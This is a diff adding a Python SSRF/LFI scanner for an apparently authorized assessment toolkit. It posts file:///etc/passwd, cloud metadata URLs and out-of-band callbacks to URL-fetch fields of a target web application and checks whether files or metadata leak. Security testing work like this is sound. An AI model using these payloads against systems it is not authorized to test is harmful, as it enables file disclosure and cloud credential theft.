@@ -1,0 +1,177 @@
+#!/usr/bin/env python3
+"""SSRF / LFI probe for server-side URL-fetch fields.
+
+Many apps take a user-supplied URL and fetch it server-side (profile-image URL,
+avatar, webhook, link preview, import-from-URL, RSS source). If the scheme/host
+isn't validated, that's SSRF (reach internal services / cloud metadata) and, with
+``file://``, local file read. OWASP Juice Shop: ``POST /profile/image/url`` with
+``imageUrl=file:///etc/passwd``.
+
+Discovery-driven: from the supplied URLs, pick endpoints whose path or a form/JSON
+field name looks URL-accepting (url, uri, imageUrl, avatar, src, link, callback,
+webhook, feed, source, fetch, target, dest). For each, submit the probe values via
+form-encoded POST and JSON POST:
+  * file:///etc/passwd  — local file read
+  * http://169.254.169.254/latest/meta-data/  — cloud metadata SSRF
+  * an optional --oast-url  — blind SSRF (confirmed out-of-band by the run's OAST)
+Confirmation tiers (precision-first):
+  * CONFIRMED — the response (or a follow-up read of the stored resource) contains
+    a local-file marker (root:.*:0:0:) or cloud-metadata marker; OR the OAST URL
+    was accepted (the run's OAST layer correlates the callback).
+  * CANDIDATE (confirmed=false) — the dangerous scheme/host was ACCEPTED (2xx/3xx)
+    while a bogus scheme was rejected: a strong SSRF surface that needs OOB proof.
+
+Emits the shared {findings,trace} shape. Bounded, in-scope only, never raises.
+"""
+from __future__ import annotations
+
+import argparse
+import json
+import os
+import re
+import sys
+import time
+from urllib.parse import urlparse
+
+try:
+    import requests
+except Exception as e:  # pragma: no cover
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-url-fetch-probe/1.0 (authorized assessment)"
+_TIMEOUT = 12
+_URL_FIELD = re.compile(r"^(url|uri|imageurl|image_url|image|avatar|src|source|link|"
+                        r"callback|webhook|feed|fetch|target|dest|destination|href|"
+                        r"redirect|next|return|photo|picture|logo)$", re.IGNORECASE)
+_PATH_HINT = re.compile(r"(image/url|/avatar|/import|/fetch|/preview|/proxy|/webhook|"
+                        r"/source|/feed|url$)", re.IGNORECASE)
+_PASSWD = re.compile(r"root:.*?:0:0:", re.DOTALL)
+_META = re.compile(r"ami-id|instance-id|iam/security-credentials|computeMetadata", re.IGNORECASE)
+_URL_FIELDS = ["imageUrl", "url", "uri", "src", "link", "avatar", "source"]
+
+
+def _session(cookie: str = ""):
+    s = requests.Session()
+    s.headers.update({"User-Agent": _UA, "Accept": "*/*"})
+    if cookie:
+        if cookie.startswith("Authorization=Bearer "):
+            s.headers["Authorization"] = cookie.split("=", 1)[1]
+        else:
+            s.headers["Cookie"] = cookie
+    return s
+
+
+def _redis_any_cookie(run_id: str) -> str:
+    if not run_id:
+        return ""
+    try:
+        import redis
+        r = redis.Redis.from_url(
+            os.environ.get("VAPT_REDIS_URL", "redis://localhost:6379/0"), socket_timeout=3)
+        for slot in ("B", "C", "A"):
+            v = r.get(f"vapt:webcookie:{run_id}:{slot}")
+            if v:
+                return v.decode() if isinstance(v, bytes) else str(v)
+    except Exception:
+        pass
+    return ""
+
+
+def _req(sess, method, url, budget, **kw):
+    if budget[0] <= 0:
+        return None
+    budget[0] -= 1
+    for _ in range(3):
+        try:
+            r = sess.request(method, url, timeout=_TIMEOUT, allow_redirects=False, **kw)
+            time.sleep(0.12)
+            return r
+        except Exception:
+            time.sleep(0.4)
+    return None
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--urls", default="")
+    ap.add_argument("--oast-url", default="")
+    ap.add_argument("--insecure", action="store_true")
+    args = ap.parse_args()
+    host = urlparse(args.target if "://" in args.target else "//" + args.target).hostname or args.target
+
+    sess = _session(_redis_any_cookie(os.environ.get("VAPT_RUN_ID", "").strip()))
+    if args.insecure:
+        sess.verify = False
+    budget = [80]
+    findings, trace, seen = [], [], set()
+
+    cands = []
+    for u in args.urls.split(","):
+        u = u.strip().split("#")[0]
+        if not u.lower().startswith(("http://", "https://")):
+            continue
+        if (urlparse(u).hostname or "").lower() != host.lower():
+            continue
+        if _PATH_HINT.search(urlparse(u).path) or any(f.lower() in u.lower() for f in _URL_FIELDS):
+            cands.append(u.split("?")[0])
+
+    payloads = [("file:///etc/passwd", "lfi"),
+                ("http://169.254.169.254/latest/meta-data/", "metadata")]
+    if args.oast_url:
+        payloads.append((args.oast_url, "oast"))
+    bogus = "zxcv://not-a-real-scheme/x"
+
+    for url in dict.fromkeys(cands)[:12] if False else list(dict.fromkeys(cands))[:12]:
+        if url in seen:
+            continue
+        seen.add(url)
+        # baseline with a bogus scheme — how does the endpoint reject bad input?
+        base_form = _req(sess, "POST", url, budget, data={_URL_FIELDS[0]: bogus})
+        base_status = base_form.status_code if base_form is not None else None
+        for field in _URL_FIELDS[:3]:
+            for pv, kind in payloads:
+                for how in ("form", "json"):
+                    kw = {"data": {field: pv}} if how == "form" else {"json": {field: pv}}
+                    r = _req(sess, "POST", url, budget, **kw)
+                    if r is None:
+                        continue
+                    body = r.text or ""
+                    st = r.status_code
+                    trace.append({"url": url, "field": field, "payload": kind,
+                                  "how": how, "status": st, "base": base_status})
+                    # CONFIRMED via content
+                    if kind == "lfi" and _PASSWD.search(body):
+                        findings.append({"type": "lfi", "severity": "critical", "url": url,
+                                         "param": field, "confirmed": True,
+                                         "evidence": f"file:///etc/passwd fetched; response contains /etc/passwd ({field}, {how})"})
+                        print(json.dumps({"findings": findings, "trace": trace[:20]})); return 0
+                    if kind == "metadata" and _META.search(body):
+                        findings.append({"type": "ssrf", "severity": "critical", "url": url,
+                                         "param": field, "confirmed": True,
+                                         "evidence": f"server fetched cloud metadata (169.254.169.254) via {field} ({how})"})
+                        print(json.dumps({"findings": findings, "trace": trace[:20]})); return 0
+                    # CANDIDATE: dangerous value accepted while bogus scheme rejected
+                    if (200 <= st < 400 and base_status is not None
+                            and base_status >= 400 and base_status != st):
+                        key = (url, kind)
+                        if key in seen:
+                            continue
+                        seen.add(key)
+                        findings.append({
+                            "type": "ssrf_lfi_surface", "severity": "high",
+                            "url": url, "param": field, "confirmed": False,
+                            "evidence": (f"{kind} value accepted ({st}) while bogus scheme "
+                                         f"rejected ({base_status}) via {field}/{how}: "
+                                         f"server-side URL fetch without scheme/host "
+                                         f"validation (needs OOB to fully confirm)"),
+                        })
+
+    print(json.dumps({"findings": findings, "trace": trace[:20],
+                      "budget_used": 80 - budget[0], "candidates": len(cands)}))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
